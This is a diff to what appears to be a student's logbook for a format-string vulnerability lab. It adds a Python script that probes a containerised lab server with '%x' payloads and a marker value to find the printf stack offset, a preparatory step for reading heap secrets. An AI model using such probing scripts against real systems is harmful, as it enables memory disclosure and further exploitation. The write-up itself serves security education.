@@ -137,6 +137,86 @@ Running this script generates payloads with increasing numbers of `%x` specifier
 
 This is confirmed by the payload length calculation: $4 + 3 \times 64 + 1 = 197$ bytes, matching the server's reported input size. Thus, the 64th `%x` prints our marker, confirming the correct offset.
 
+We also created a script called `find_offset.py` that automatically discovers the format-string offset by sending payloads with increasing numbers of %x specifiers to the server and checking container logs for the 0xcafebabe marker. It repeats this process until the marker appears, revealing the correct argument position in printf's stack.
+
+
+`find_offset.py`
+
+``` py
+#!/usr/bin/env python3
+import subprocess
+import time
+
+
+def get_container_id_by_ip(target_ip="10.9.0.5"):
+    try:
+        # Get running containers, filter by IP in name
+        result = subprocess.run(
+            ["docker", "ps", "--format", "{{.ID}} {{.Names}}"],
+            capture_output=True, text=True, check=True
+        )
+        for line in result.stdout.strip().splitlines():
+            if not line.strip():
+                continue
+            cid, name = line.split(maxsplit=1)
+            if target_ip in name:
+                return cid
+    except Exception as e:
+        print(f"[!] Failed to find container for {target_ip}: {e}")
+    return None
+
+
+# Configuration
+MARKER = 0xcafebabe
+MARKER_BYTES = MARKER.to_bytes(4, 'little')  # b'\xbe\xba\xfe\xca'
+IP, PORT = "10.9.0.5", "9090"
+CONTAINER = get_container_id_by_ip(target_ip="10.9.0.5")
+SEARCH_RANGE = range(1, 100)  # 1 to 100 inclusive
+
+print("[+] Format String Offset Finder (Linear Search)")
+print(f"[-] Target: {IP}:{PORT}")
+print(f"[-] Container: {CONTAINER}")
+print(f"[-] Marker: 0x{MARKER:08x} → bytes {MARKER_BYTES}")
+print()
+
+found = None
+for step, n in enumerate(SEARCH_RANGE, 1):
+    #payload = MARKER_BYTES + f"%{n}$x\n".encode("latin-1")
+    payload = MARKER_BYTES + (b"|%x" * n) + b"\n"
+    print(f"[{step}] Trying N = {n} → payload with {n} %x specifiers")
+
+    # Send payload
+    subprocess.run(["timeout", "1", "nc", IP, PORT],
+                   input=payload, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+
+    time.sleep(0.3)  # Let server process & log
+
+    # Check logs
+    try:
+        logs = subprocess.run(["docker", "logs", CONTAINER],
+                              capture_output=True, text=True, check=True).stdout
+        if "cafebabe" in logs.lower():
+            found = n
+            print(f"FOUND! Marker at N = {n}")
+            break
+    except Exception:
+        pass
+
+print()
+if found is not None:
+    print(f"Result: Your input starts at argument position {found}")
+
+else:
+    print("Marker not found.")
+```
+
+![find_offset_start](./docs/images/logbook6/find_offset_1.png)
+![find_offset_end](./docs/images/logbook6/find_offset_2.png)
+![find_offset_server](./docs/images/logbook6/find_offset_server.png)
+
+
+
+
 #### Task 2.B: Heap Data
 
 **Objective:** Print out a secret message stored in the heap by leveraging the format string vulnerability to read arbitrary memory.
